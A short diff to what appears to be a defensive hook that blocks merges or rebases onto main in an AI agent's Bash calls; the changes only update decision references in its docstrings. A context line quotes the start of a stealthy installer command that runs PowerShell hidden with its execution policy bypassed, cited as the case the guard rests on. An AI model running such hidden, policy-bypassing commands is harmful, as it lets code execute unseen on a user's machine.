@@ -39,7 +39,8 @@ there because integration without the gate is the failure this harness is
 being rebuilt to prevent, and because this hook sees only Claude Bash calls,
 it is the weaker of the two layers that enforce it. It refuses only a merge or
 rebase run as a command where it would land on main/master in a main
-checkout; text and lane worktrees pass (d-ah-20261016-151232).
+checkout; text and lane worktrees pass (d-ah-20261105-124215, which keeps
+this narrowing and adds a pass for throwaway clones not yet implemented here).
 
 Grounded in a real donor: the 2026-07-21 agents-council harvest found an
 installer that ran `powershell -ExecutionPolicy Bypass -WindowStyle Hidden
@@ -167,7 +168,7 @@ def farm_violation(command: str, cwd: str | None = None) -> tuple[str, str] | No
     """Refuse a merge or rebase only where it lands on main in a main checkout.
 
     Taking main into a lane branch in its linked worktree passes, and so does
-    the phrase inside text handed to a worker (d-ah-20261016-151232).
+    the phrase inside text handed to a worker (d-ah-20261105-124215).
     """
     base = cwd or os.getcwd()
     text = HEREDOC.sub("", command)
